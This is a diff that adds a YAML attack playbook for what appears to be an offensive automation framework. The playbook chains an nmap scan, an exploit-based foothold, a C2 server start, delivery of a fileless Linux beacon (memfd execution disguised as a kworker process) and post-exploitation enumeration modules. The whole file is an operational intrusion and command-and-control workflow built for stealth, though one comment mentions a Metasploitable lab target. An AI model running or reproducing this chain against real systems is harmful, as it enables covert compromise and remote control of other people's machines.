@@ -1,0 +1,108 @@
+name: apt_linux_blacksandbeacon
+version: 1
+description: 'Linux fileless beacon deploy: builds the blacksandbeacon ELF, stages
+  the /s/ implant files on the C2 and delivers the fallback-chained memfd one-liner
+  over an atomic foothold (exploit=<atomic exploit id>) or an existing session on
+  client_target. The beacon never touches disk (memfd_create + execve, argv[0]
+  kworker camo) and answers BOFs (bof_run/bof_train). Windows targets use
+  apt_compressloader_beacon instead. The C2 must be running (c2_server start or
+  python3 lazyc2.py).'
+enabled: true
+tags:
+- apt
+- linux
+- beacon
+- blacksandbeacon
+- c2
+- stealth
+platforms:
+- linux
+defaults:
+  lhost: 127.0.0.1
+  lport: '4444'
+  c2_port: '4444'
+  exploit: ''
+  client: blacksandbeacon
+  client_target: ''
+  bofs_run: whoami_linux,is_sudo,suid_enum
+  bof_wait: '20'
+  beacon_wait: '45'
+steps:
+- id: scope
+  phase: recon
+  description: Bind the engagement target.
+  run: assign target {target}
+- id: scan
+  phase: recon
+  description: 'Quiet TCP-connect scan once (no sudo, no rescan): produces the nmap XML contract.'
+  run: nmap -Pn -sT -sV --open -p 21,22,23,25,80,111,445,139,1433,2121,2375,2376,3306,3389,5432,5900,5985,6000,8009,8080
+    -oA sessions/scan_{target}.nmap {target}
+  skip_if_exists: sessions/scan_{target}.nmap.xml
+  timeout: 900
+- id: entry
+  phase: exploit
+  description: Open the foothold through the atomic exploit bridge.
+  run: python3 modules/atomic_exploit_bridge.py run --id {exploit} --rhost {target}
+    --lhost {lhost} --lport {lport} --feed
+  when: exploit
+  timeout: 300
+  continue_on_error: false
+  sinks:
+  - world_model
+  - killchain
+  - intel_graph
+  - attack_graph
+  - c2_surfaces
+  - objectives
+  - report
+- id: c2_ready
+  phase: c2
+  description: Ensure the headless C2 (stage endpoint + beacon channel) is up.
+  run: c2_server start --port {c2_port}
+  timeout: 120
+  continue_on_error: true
+- id: beacon_build
+  phase: c2
+  description: Build the beacon ELF and stage it with its config on the C2 paths.
+  run: blacksandbeacon
+  timeout: 900
+  continue_on_error: false
+- id: deliver_auto
+  phase: c2
+  description: Push the beacon over the foothold opened on the target itself.
+  run: bof_deploy {client} {target} --wait {beacon_wait}
+  when: exploit and not client_target
+  capture: beacon_checkin
+  capture_regex: 'checked in: (?P<beacon_client_id>[A-Za-z0-9_-]+)'
+  timeout: 240
+- id: deliver_explicit
+  phase: c2
+  description: Push the beacon over an existing session on client_target (modern
+    userland required; metasploitable2 i386 needs this override).
+  run: bof_deploy {client} {client_target} --wait {beacon_wait}
+  when: client_target
+  capture: beacon_checkin
+  capture_regex: 'checked in: (?P<beacon_client_id>[A-Za-z0-9_-]+)'
+  timeout: 240
+- id: bof_sweep
+  phase: c2
+  description: Run the BOF train over the live beacon and collect in-beacon outputs.
+  run: bof_train {beacon_client_id} --bofs {bofs_run} --wait {bof_wait}
+  when: beacon_client_id
+  timeout: 300
+- id: verify_beacons
+  phase: postexp
+  description: List every beacon the C2 has seen for this run.
+  run: bof_beacons
+  timeout: 60
+  continue_on_error: true
+- id: sync
+  phase: report
+  description: Mirror the loop graphs into world model and objectives.
+  run: lazy_sync
+  continue_on_error: true
+- id: session
+  phase: report
+  description: Refresh the C2 session report.
+  run: create_session_json
+  continue_on_error: true
